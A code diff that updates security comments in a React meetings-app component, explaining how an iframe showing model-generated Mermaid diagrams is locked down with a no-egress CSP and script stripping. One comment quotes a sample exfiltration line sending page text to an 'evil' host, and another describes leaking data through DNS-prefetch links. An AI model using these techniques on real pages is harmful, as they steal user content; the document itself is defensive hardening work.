@@ -18,15 +18,15 @@
 //      `new Image().src = 'https://evil/?d='+document.body.innerText` both work
 //      fine from one. So the srcdoc is built by `buildSketchSrcdoc`, which
 //      prepends a CSP that denies all egress (`connect-src 'none'`, `img-src`
-//      with no `https:`) and pins scripts to the same-origin vendored Mermaid
-//      file. The frame needs no network, so it is granted none.
+//      with no `https:`) and pins scripts to two same-origin files, the vendored
+//      Mermaid and our bootstrap. The frame needs no network, so it is granted none.
 //   3. Nor was the CSP sufficient on its own while it granted `script-src
 //      'unsafe-inline'` for the Mermaid bootstrap: the MODEL's inline script ran
 //      too, and script can stream the transcript out through
 //      `<link rel="dns-prefetch">` lookups that no CSP directive governs. So
 //      `buildSketchSrcdoc` strips the model's scripts, event handlers, and
 //      speculative/navigational elements before serializing, and the CSP now
-//      admits inline script only by the SHA-256 of our own bootstrap.
+//      admits no inline script at all.
 //
 // The diagram still renders: Mermaid is driven by OUR bootstrap from the
 // declarative `div.mermaid` markup the agent is instructed to emit, so removing
@@ -433,7 +433,7 @@ export default function AgentPanel({
             title={i18nT('apps.meetings.agentPanel.diagramFrameTitle', { name: agent.name })}
             // buildSketchSrcdoc strips the model's scripts/handlers, then wraps
             // what is left in a CSP that denies all network egress and pins
-            // scripts to our vendored same-origin Mermaid.
+            // scripts to our two same-origin files.
             // `window.location.origin` is required (not a bare path): the frame is
             // null-origin, so a relative /vendor/... URL would not resolve and the
             // CSP cannot use 'self'. Guarded for a non-browser test/SSR context —
